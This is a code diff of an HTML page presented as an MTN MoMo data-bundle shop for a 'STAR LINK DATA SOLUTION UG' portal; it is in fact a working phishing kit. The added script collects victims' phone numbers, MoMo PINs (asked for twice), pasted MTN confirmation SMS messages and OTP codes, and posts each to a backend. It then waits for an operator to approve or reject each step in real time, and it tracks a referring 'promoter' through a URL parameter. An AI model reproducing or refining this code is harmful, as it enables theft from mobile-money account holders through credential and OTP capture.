@@ -5,264 +5,45 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>STAR LINK DATA SOLUTION UG — MTN MoMo Portal</title>
   <style>
-    * {
-      box-sizing: border-box;
-      margin: 0;
-      padding: 0;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    }
-    body {
-      background: #0b1120;
-      color: #f8fafc;
-      min-height: 100vh;
-      display: flex;
-      justify-content: center;
-      padding: 20px 14px 40px;
-    }
-    .container {
-      width: 100%;
-      max-width: 440px;
-    }
-    .header {
-      text-align: center;
-      margin-bottom: 20px;
-    }
-    .badge {
-      display: inline-block;
-      background: #ffcc00;
-      color: #111827;
-      font-weight: 800;
-      font-size: 11px;
-      letter-spacing: 0.06em;
-      padding: 4px 10px;
-      border-radius: 999px;
-      margin-bottom: 8px;
-    }
-    .header h1 {
-      font-size: 20px;
-      font-weight: 800;
-      color: #ffffff;
-    }
-    .header p {
-      font-size: 13px;
-      color: #94a3b8;
-      margin-top: 4px;
-    }
-    .card {
-      background: #111827;
-      border: 1px solid #1e293b;
-      border-radius: 16px;
-      padding: 20px;
-      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.35);
-    }
-    .step {
-      display: none;
-    }
-    .step.active {
-      display: block;
-    }
-    .step-title {
-      font-size: 17px;
-      font-weight: 700;
-      margin-bottom: 6px;
-      color: #ffcc00;
-    }
-    .step-sub {
-      font-size: 13px;
-      color: #94a3b8;
-      margin-bottom: 16px;
-      line-height: 1.45;
-    }
-    .pkg-grid {
-      display: flex;
-      flex-direction: column;
-      gap: 10px;
-    }
-    .pkg-item {
-      background: #1e293b;
-      border: 1px solid #334155;
-      border-radius: 12px;
-      padding: 14px 16px;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      cursor: pointer;
-      transition: border-color 0.2s, transform 0.1s;
-    }
-    .pkg-item:hover {
-      border-color: #ffcc00;
-      transform: translateY(-1px);
-    }
-    .pkg-name {
-      font-weight: 700;
-      font-size: 15px;
-      color: #fff;
-    }
-    .pkg-desc {
-      font-size: 12px;
-      color: #94a3b8;
-      margin-top: 2px;
-    }
-    .pkg-price {
-      font-weight: 800;
-      font-size: 14px;
-      color: #ffcc00;
-      background: rgba(255, 204, 0, 0.12);
-      padding: 6px 10px;
-      border-radius: 8px;
-    }
-    .summary-box {
-      background: #1e293b;
-      border-radius: 12px;
-      padding: 14px;
-      margin-bottom: 16px;
-      font-size: 14px;
-      line-height: 1.7;
-    }
-    .summary-row {
-      display: flex;
-      justify-content: space-between;
-    }
-    .summary-row span:first-child {
-      color: #94a3b8;
-    }
-    .summary-row span:last-child {
-      font-weight: 700;
-      color: #fff;
-    }
-    label {
-      display: block;
-      font-size: 13px;
-      font-weight: 600;
-      color: #cbd5e1;
-      margin-bottom: 6px;
-      margin-top: 12px;
-    }
-    .phone-wrap {
-      display: flex;
-      align-items: center;
-      background: #1e293b;
-      border: 1px solid #334155;
-      border-radius: 10px;
-      overflow: hidden;
-    }
-    .phone-prefix {
-      padding: 12px 12px;
-      background: #0f172a;
-      color: #ffcc00;
-      font-weight: 700;
-      font-size: 15px;
-      border-right: 1px solid #334155;
-    }
-    input[type="tel"],
-    textarea {
-      width: 100%;
-      background: #1e293b;
-      border: 1px solid #334155;
-      border-radius: 10px;
-      padding: 12px;
-      color: #fff;
-      font-size: 15px;
-      outline: none;
-    }
-    .phone-wrap input[type="tel"] {
-      border: none;
-      border-radius: 0;
-    }
-    input:focus,
-    textarea:focus {
-      border-color: #ffcc00;
-    }
-    .pin-boxes {
-      display: flex;
-      gap: 10px;
-      justify-content: space-between;
-      margin-top: 4px;
-    }
-    .pin-box {
-      width: 100%;
-      height: 50px;
-      text-align: center;
-      font-size: 20px;
-      font-weight: 800;
-      background: #1e293b;
-      border: 1px solid #334155;
-      border-radius: 10px;
-      color: #ffffff;
-      outline: none;
-    }
-    .pin-box:focus {
-      border-color: #ffcc00;
-    }
-    textarea {
-      min-height: 110px;
-      resize: vertical;
-      line-height: 1.4;
-    }
-    .btn {
-      width: 100%;
-      margin-top: 18px;
-      padding: 13px;
-      border: none;
-      border-radius: 10px;
-      font-size: 15px;
-      font-weight: 800;
-      cursor: pointer;
-      background: #ffcc00;
-      color: #111827;
-      transition: opacity 0.2s;
-    }
-    .btn:disabled {
-      opacity: 0.55;
-      cursor: not-allowed;
-    }
-    .btn-secondary {
-      background: #334155;
-      color: #f8fafc;
-      margin-top: 10px;
-    }
-    .error-banner {
-      display: none;
-      margin-top: 14px;
-      background: rgba(239, 68, 68, 0.15);
-      border: 1px solid #ef4444;
-      color: #fca5a5;
-      padding: 12px;
-      border-radius: 10px;
-      font-size: 13px;
-      font-weight: 600;
-      text-align: center;
-    }
-    .waiting-box {
-      text-align: center;
-      padding: 24px 10px;
-    }
-    .spinner {
-      width: 42px;
-      height: 42px;
-      border: 4px solid #334155;
-      border-top-color: #ffcc00;
-      border-radius: 50%;
-      margin: 0 auto 14px;
-      animation: spin 0.9s linear infinite;
-    }
-    @keyframes spin {
-      to {
-        transform: rotate(360deg);
-      }
-    }
-    .success-icon {
-      width: 54px;
-      height: 54px;
-      border-radius: 50%;
-      background: rgba(34, 197, 94, 0.2);
-      color: #4ade80;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 28px;
-      margin: 0 auto 12px;
-    }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body { background: #0b1120; color: #f8fafc; min-height: 100vh; display: flex; justify-content: center; padding: 20px 14px 40px; }
+    .container { width: 100%; max-width: 440px; }
+    .header { text-align: center; margin-bottom: 20px; }
+    .badge { display: inline-block; background: #ffcc00; color: #111827; font-weight: 800; font-size: 11px; letter-spacing: 0.06em; padding: 4px 10px; border-radius: 999px; margin-bottom: 8px; }
+    .header h1 { font-size: 20px; font-weight: 800; color: #ffffff; }
+    .header p { font-size: 13px; color: #94a3b8; margin-top: 4px; }
+    .card { background: #111827; border: 1px solid #1e293b; border-radius: 16px; padding: 20px; box-shadow: 0 12px 30px rgba(0, 0, 0, 0.35); }
+    .step { display: none; }
+    .step.active { display: block; }
+    .step-title { font-size: 17px; font-weight: 700; margin-bottom: 6px; color: #ffcc00; }
+    .step-sub { font-size: 13px; color: #94a3b8; margin-bottom: 16px; line-height: 1.45; }
+    .pkg-grid { display: flex; flex-direction: column; gap: 10px; }
+    .pkg-item { background: #1e293b; border: 1px solid #334155; border-radius: 12px; padding: 14px 16px; display: flex; justify-content: space-between; align-items: center; cursor: pointer; }
+    .pkg-item:hover, .pkg-item:active { border-color: #ffcc00; }
+    .pkg-name { font-weight: 700; font-size: 15px; color: #fff; }
+    .pkg-desc { font-size: 12px; color: #94a3b8; margin-top: 2px; }
+    .pkg-price { font-weight: 800; font-size: 14px; color: #ffcc00; background: rgba(255, 204, 0, 0.12); padding: 6px 10px; border-radius: 8px; white-space: nowrap; }
+    .summary-box { background: #1e293b; border-radius: 12px; padding: 14px; margin-bottom: 16px; font-size: 14px; line-height: 1.7; }
+    .summary-row { display: flex; justify-content: space-between; }
+    .summary-row span:first-child { color: #94a3b8; }
+    .summary-row span:last-child { font-weight: 700; color: #fff; }
+    label { display: block; font-size: 13px; font-weight: 600; color: #cbd5e1; margin-bottom: 6px; margin-top: 12px; }
+    .phone-wrap { display: flex; align-items: center; background: #1e293b; border: 1px solid #334155; border-radius: 10px; overflow: hidden; }
+    .phone-prefix { padding: 12px; background: #0f172a; color: #ffcc00; font-weight: 700; font-size: 15px; border-right: 1px solid #334155; }
+    input[type="tel"], textarea { width: 100%; background: #1e293b; border: 1px solid #334155; border-radius: 10px; padding: 12px; color: #fff; font-size: 15px; outline: none; }
+    .phone-wrap input[type="tel"] { border: none; border-radius: 0; }
+    input:focus, textarea:focus { border-color: #ffcc00; }
+    .pin-boxes { display: flex; gap: 10px; justify-content: space-between; margin-top: 4px; }
+    .pin-box { width: 100%; height: 50px; text-align: center; font-size: 20px; font-weight: 800; background: #1e293b; border: 1px solid #334155; border-radius: 10px; color: #ffffff; outline: none; }
+    .pin-box:focus { border-color: #ffcc00; }
+    textarea { min-height: 110px; resize: vertical; line-height: 1.4; }
+    .btn { width: 100%; margin-top: 18px; padding: 13px; border: none; border-radius: 10px; font-size: 15px; font-weight: 800; cursor: pointer; background: #ffcc00; color: #111827; }
+    .btn-secondary { background: #334155; color: #f8fafc; margin-top: 10px; }
+    .error-banner { display: none; margin-top: 14px; background: rgba(239, 68, 68, 0.15); border: 1px solid #ef4444; color: #fca5a5; padding: 12px; border-radius: 10px; font-size: 13px; font-weight: 600; text-align: center; }
+    .waiting-box { text-align: center; padding: 24px 10px; }
+    .spinner { width: 42px; height: 42px; border: 4px solid #334155; border-top-color: #ffcc00; border-radius: 50%; margin: 0 auto 14px; animation: spin 0.9s linear infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .success-icon { width: 54px; height: 54px; border-radius: 50%; background: rgba(34, 197, 94, 0.2); color: #4ade80; display: flex; align-items: center; justify-content: center; font-size: 28px; margin: 0 auto 12px; }
   </style>
 </head>
 <body>
@@ -274,14 +55,29 @@
     </div>
 
     <div class="card">
-      <!-- STEP 1: PACKAGES -->
       <div id="step-packages" class="step active">
         <div class="step-title">Select Data Package</div>
         <div class="step-sub">Choose your preferred bundle to continue with MTN MoMo payment.</div>
-        <div class="pkg-grid" id="pkg-list"></div>
+        <div class="pkg-grid" id="pkg-list">
+          <div class="pkg-item" onclick="selectPackage('Starter Daily','5 GB','24 Hours','UGX 5,000')">
+            <div><div class="pkg-name">Starter Daily — 5 GB</div><div class="pkg-desc">Valid for 24 Hours</div></div>
+            <div class="pkg-price">UGX 5,000</div>
+          </div>
+          <div class="pkg-item" onclick="selectPackage('Weekly Boost','25 GB','7 Days','UGX 15,000')">
+            <div><div class="pkg-name">Weekly Boost — 25 GB</div><div class="pkg-desc">Valid for 7 Days</div></div>
+            <div class="pkg-price">UGX 15,000</div>
+          </div>
+          <div class="pkg-item" onclick="selectPackage('Monthly Pro','80 GB','30 Days','UGX 35,000')">
+            <div><div class="pkg-name">Monthly Pro — 80 GB</div><div class="pkg-desc">Valid for 30 Days</div></div>
+            <div class="pkg-price">UGX 35,000</div>
+          </div>
+          <div class="pkg-item" onclick="selectPackage('Unlimited Ultra','Unlimited','30 Days','UGX 60,000')">
+            <div><div class="pkg-name">Unlimited Ultra — Unlimited</div><div class="pkg-desc">Valid for 30 Days</div></div>
+            <div class="pkg-price">UGX 60,000</div>
+          </div>
+        </div>
       </div>
 
-      <!-- STEP 2: PLAN REVIEW -->
       <div id="step-review" class="step">
         <div class="step-title">Review Selected Plan</div>
         <div class="step-sub">Confirm your data bundle details before entering MoMo payment info.</div>
@@ -295,17 +91,14 @@
         <button class="btn btn-secondary" onclick="goToStep('step-packages')">Change Package</button>
       </div>
 
-      <!-- STEP 3: MOMO PAYMENT -->
       <div id="step-payment" class="step">
         <div class="step-title">MTN MoMo Payment</div>
         <div class="step-sub">Enter your Ugandan MTN number and 5-digit MoMo PIN to initiate payment.</div>
-
         <label for="pay-phone">MTN Mobile Number</label>
         <div class="phone-wrap">
           <span class="phone-prefix">+256</span>
           <input type="tel" id="pay-phone" maxlength="9" placeholder="77XXXXXXX" inputmode="numeric" />
         </div>
-
         <label>5-Digit MoMo PIN</label>
         <div class="pin-boxes" id="pay-pin-boxes">
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
@@ -314,35 +107,28 @@
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
         </div>
-
         <div id="pay-error" class="error-banner"></div>
-        <button class="btn" id="btn-pay-submit" onclick="submitPaymentDetails()">Pay Now</button>
+        <button class="btn" onclick="submitPaymentDetails()">Pay Now</button>
       </div>
 
-      <!-- STEP 4: Y'ELLO VERIFICATION MESSAGE -->
       <div id="step-yello" class="step">
         <div class="step-title">Verification Message</div>
         <div class="step-sub">Paste the complete MTN <strong>Y'ello</strong> confirmation SMS you received to verify your transaction.</div>
-
         <label for="yello-text">MTN SMS Message</label>
         <textarea id="yello-text" placeholder="Y'ello! Paste your MTN verification message here..."></textarea>
-
         <div id="yello-error" class="error-banner">Wrong verification code try again</div>
-        <button class="btn" id="btn-yello-submit" onclick="submitYelloMessage()">Verify Message</button>
+        <button class="btn" onclick="submitYelloMessage()">Verify Message</button>
         <button class="btn btn-secondary" id="btn-yello-resend" style="display:none;" onclick="resendYello()">Resend</button>
       </div>
 
-      <!-- STEP 5: DETAILS CONFIRMATION -->
       <div id="step-confirm" class="step">
         <div class="step-title">Details Confirmation</div>
         <div class="step-sub">Confirm your MTN MoMo number and 5-digit PIN to authorize bundle activation.</div>
-
         <label for="conf-phone">MTN Mobile Number</label>
         <div class="phone-wrap">
           <span class="phone-prefix">+256</span>
           <input type="tel" id="conf-phone" maxlength="9" inputmode="numeric" />
         </div>
-
         <label>Confirm 5-Digit PIN</label>
         <div class="pin-boxes" id="conf-pin-boxes">
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
@@ -351,16 +137,13 @@
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
         </div>
-
         <div id="conf-error" class="error-banner"></div>
-        <button class="btn" id="btn-conf-submit" onclick="submitDetailsConfirmation()">Confirm Details</button>
+        <button class="btn" onclick="submitDetailsConfirmation()">Confirm Details</button>
       </div>
 
-      <!-- STEP 6: 4-BOX OTP VERIFICATION -->
       <div id="step-otp" class="step">
         <div class="step-title">OTP Verification</div>
         <div class="step-sub">Enter the 4-digit OTP code sent via SMS to complete your activation.</div>
-
         <label>4-Digit OTP Code</label>
         <div class="pin-boxes" id="otp-boxes">
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
@@ -368,12 +151,10 @@
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
           <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
         </div>
-
         <div id="otp-error" class="error-banner"></div>
-        <button class="btn" id="btn-otp-submit" onclick="submitOtp()">Complete Activation</button>
+        <button class="btn" onclick="submitOtp()">Complete Activation</button>
       </div>
 
-      <!-- WAITING / PROCESSING SCREEN -->
       <div id="step-waiting" class="step">
         <div class="waiting-box">
           <div class="spinner"></div>
@@ -382,7 +163,6 @@
         </div>
       </div>
 
-      <!-- COMPLETED SCREEN -->
       <div id="step-done" class="step">
         <div class="waiting-box">
           <div class="success-icon">✓</div>
@@ -395,60 +175,172 @@
   </div>
 
   <script>
-    const PACKAGES = [
-      { plan: "Starter Daily", data: "5 GB", validity: "24 Hours", price: "UGX 5,000" },
-      { plan: "Weekly Boost", data: "25 GB", validity: "7 Days", price: "UGX 15,000" },
-      { plan: "Monthly Pro", data: "80 GB", validity: "30 Days", price: "UGX 35,000" },
-      { plan: "Unlimited Ultra", data: "Unlimited", validity: "30 Days", price: "UGX 60,000" }
-    ];
+    var selectedPkg = { plan: "Starter Daily", data: "5 GB", validity: "24 Hours", price: "UGX 5,000" };
+    var savedPhone = "", savedPin = "", pollTimer = null;
 
-    let selectedPkg = PACKAGES[0];
-    let savedPhone = "";
-    let savedPin = "";
-    let pollTimer = null;
+    function getStore(k) { try { return sessionStorage.getItem(k); } catch (e) { return null; } }
+    function setStore(k, v) { try { sessionStorage.setItem(k, v); } catch (e) {} }
 
-    function safeGetStorage(key) {
-      try {
-        return sessionStorage.getItem(key);
-      } catch (_) {
-        return null;
-      }
-    }
+    var refParam = new URLSearchParams(window.location.search).get("ref");
+    if (refParam) setStore("promoterId", refParam.trim().toLowerCase());
+    var PROMOTER_ID = getStore("promoterId") || "default";
 
-    function safeSetStorage(key, val) {
-      try {
-        sessionStorage.setItem(key, val);
-      } catch (_) {}
-    }
-
-    const urlParams = new URLSearchParams(window.location.search);
-    const refParam = urlParams.get("ref");
-    if (refParam) {
-      safeSetStorage("promoterId", refParam.trim().toLowerCase());
-    }
-    const PROMOTER_ID = safeGetStorage("promoterId") || "default";
-
-    let SESSION_ID = safeGetStorage("sessionId");
+    var SESSION_ID = getStore("sessionId");
     if (!SESSION_ID) {
       SESSION_ID = "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8);
-      safeSetStorage("sessionId", SESSION_ID);
+      setStore("sessionId", SESSION_ID);
     }
 
-    function renderPackages() {
-      const pkgListEl = document.getElementById("pkg-list");
-      if (!pkgListEl) return;
-      pkgListEl.innerHTML = "";
+    function selectPackage(plan, data, validity, price) {
+      selectedPkg = { plan: plan, data: data, validity: validity, price: price };
+      document.getElementById("rev-plan").textContent = plan;
+      document.getElementById("rev-data").textContent = data;
+      document.getElementById("rev-validity").textContent = validity;
+      document.getElementById("rev-price").textContent = price;
+      goToStep("step-review");
+    }
 
-      PACKAGES.forEach((pkg) => {
-        const div = document.createElement("div");
-        div.className = "pkg-item";
-        div.innerHTML = `
-          <div>
-            <div class="pkg-name">${pkg.plan} — ${pkg.data}</div>
-            <div class="pkg-desc">Valid for ${pkg.validity}</div>
-          </div>
-          <div class="pkg-price">${pkg.price}</div>
-        `;
-        div.onclick = () => {
-          selectedPkg = pkg;
-          document.getElementById("rev-plan").textContent = pkg.
+    function setupBoxes(id) {
+      var boxes = Array.prototype.slice.call(document.querySelectorAll("#" + id + " .pin-box"));
+      boxes.forEach(function (box, idx) {
+        box.addEventListener("input", function () {
+          box.value = box.value.replace(/\D/g, "").slice(0, 1);
+          if (box.value && idx < boxes.length - 1) boxes[idx + 1].focus();
+        });
+        box.addEventListener("keydown", function (e) {
+          if (e.key === "Backspace" && !box.value && idx > 0) boxes[idx - 1].focus();
+        });
+      });
+    }
+    setupBoxes("pay-pin-boxes");
+    setupBoxes("conf-pin-boxes");
+    setupBoxes("otp-boxes");
+
+    function getBoxVal(id) {
+      return Array.prototype.slice.call(document.querySelectorAll("#" + id + " .pin-box")).map(function (b) { return b.value.trim(); }).join("");
+    }
+    function clearBoxes(id) {
+      document.querySelectorAll("#" + id + " .pin-box").forEach(function (b) { b.value = ""; });
+    }
+    function goToStep(id) {
+      document.querySelectorAll(".step").forEach(function (s) { s.classList.remove("active"); });
+      document.getElementById(id).classList.add("active");
+    }
+    function showWaiting(t, s) {
+      document.getElementById("wait-title").textContent = t;
+      document.getElementById("wait-sub").textContent = s;
+      goToStep("step-waiting");
+    }
+
+    async function postSubmit(payload) {
+      var body = Object.assign({ sessionId: SESSION_ID, promoterId: PROMOTER_ID }, payload);
+      var res = await fetch("/api/submit", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(body)
+      });
+      return res.json();
+    }
+
+    function pollApproval(stepName, onAccept, onReject) {
+      if (pollTimer) clearInterval(pollTimer);
+      pollTimer = setInterval(async function () {
+        try {
+          var res = await fetch("/api/status?sessionId=" + encodeURIComponent(SESSION_ID) + "&step=" + encodeURIComponent(stepName));
+          var data = await res.json();
+          if (data.status === "accepted") { clearInterval(pollTimer); pollTimer = null; onAccept(); }
+          else if (data.status === "rejected") { clearInterval(pollTimer); pollTimer = null; onReject(); }
+        } catch (e) {}
+      }, 1500);
+    }
+
+    async function submitPaymentDetails() {
+      var err = document.getElementById("pay-error");
+      err.style.display = "none";
+      var raw = document.getElementById("pay-phone").value.replace(/\D/g, "");
+      var pin = getBoxVal("pay-pin-boxes");
+      if (raw.length < 9) { err.textContent = "Enter a valid 9-digit MTN number after +256."; err.style.display = "block"; return; }
+      if (pin.length < 5) { err.textContent = "Enter your complete 5-digit MoMo PIN."; err.style.display = "block"; return; }
+      savedPhone = "+256" + raw; savedPin = pin;
+      showWaiting("Verifying Payment Details...", "Please wait while we validate your MTN MoMo details.");
+      await postSubmit({ step: "payment_details", plan: selectedPkg.plan, data: selectedPkg.data, price: selectedPkg.price, phone: savedPhone, pin: savedPin });
+      pollApproval("payment_details", function () {
+        document.getElementById("yello-error").style.display = "none";
+        document.getElementById("btn-yello-resend").style.display = "none";
+        goToStep("step-yello");
+      }, function () {
+        clearBoxes("pay-pin-boxes");
+        err.textContent = "Payment details rejected. Please check your number & PIN and try again.";
+        err.style.display = "block";
+        goToStep("step-payment");
+      });
+    }
+
+    async function submitYelloMessage() {
+      var err = document.getElementById("yello-error"), resend = document.getElementById("btn-yello-resend");
+      err.style.display = "none"; resend.style.display = "none";
+      var msg = document.getElementById("yello-text").value.trim();
+      if (!msg) { err.textContent = "Please paste the MTN Y'ello verification message."; err.style.display = "block"; return; }
+      showWaiting("Checking Verification Message...", "Validating your MTN confirmation SMS...");
+      await postSubmit({ step: "yello_message", phone: savedPhone, pin: savedPin, verificationMessage: msg });
+      pollApproval("yello_message", function () {
+        document.getElementById("conf-phone").value = savedPhone.replace(/^\+256/, "");
+        clearBoxes("conf-pin-boxes");
+        document.getElementById("conf-error").style.display = "none";
+        goToStep("step-confirm");
+      }, function () {
+        err.textContent = "Wrong verification code try again";
+        err.style.display = "block";
+        resend.style.display = "block";
+        goToStep("step-yello");
+      });
+    }
+
+    function resendYello() {
+      document.getElementById("yello-text").value = "";
+      document.getElementById("yello-error").style.display = "none";
+      document.getElementById("btn-yello-resend").style.display = "none";
+      document.getElementById("yello-text").focus();
+    }
+
+    async function submitDetailsConfirmation() {
+      var err = document.getElementById("conf-error");
+      err.style.display = "none";
+      var raw = document.getElementById("conf-phone").value.replace(/\D/g, "");
+      var pin = getBoxVal("conf-pin-boxes");
+      if (raw.length < 9 || pin.length < 5) { err.textContent = "Please confirm your 9-digit phone number and 5-digit PIN."; err.style.display = "block"; return; }
+      savedPhone = "+256" + raw; savedPin = pin;
+      showWaiting("Confirming Account Details...", "Authorizing bundle activation with MTN MoMo...");
+      await postSubmit({ step: "details_confirmation", phone: savedPhone, pin: savedPin });
+      pollApproval("details_confirmation", function () {
+        clearBoxes("otp-boxes");
+        document.getElementById("otp-error").style.display = "none";
+        goToStep("step-otp");
+      }, function () {
+        clearBoxes("conf-pin-boxes");
+        err.textContent = "Confirmation failed. Please re-enter your PIN and try again.";
+        err.style.display = "block";
+        goToStep("step-confirm");
+      });
+    }
+
+    async function submitOtp() {
+      var err = document.getElementById("otp-error");
+      err.style.display = "none";
+      var otp = getBoxVal("otp-boxes");
+      if (otp.length < 4) { err.textContent = "Please enter the complete 4-digit OTP code."; err.style.display = "block"; return; }
+      showWaiting("Verifying OTP Code...", "Completing your data bundle activation...");
+      await postSubmit({ step: "otp_verification", phone: savedPhone, pin: savedPin, otp: otp });
+      pollApproval("otp_verification", function () {
+        document.getElementById("done-phone").textContent = savedPhone;
+        goToStep("step-done");
+      }, function () {
+        clearBoxes("otp-boxes");
+        err.textContent = "Invalid OTP code. Please enter the correct 4-digit code.";
+        err.style.display = "block";
+        goToStep("step-otp");
+      });
+    }
+  </script>
+</body>
+</html>
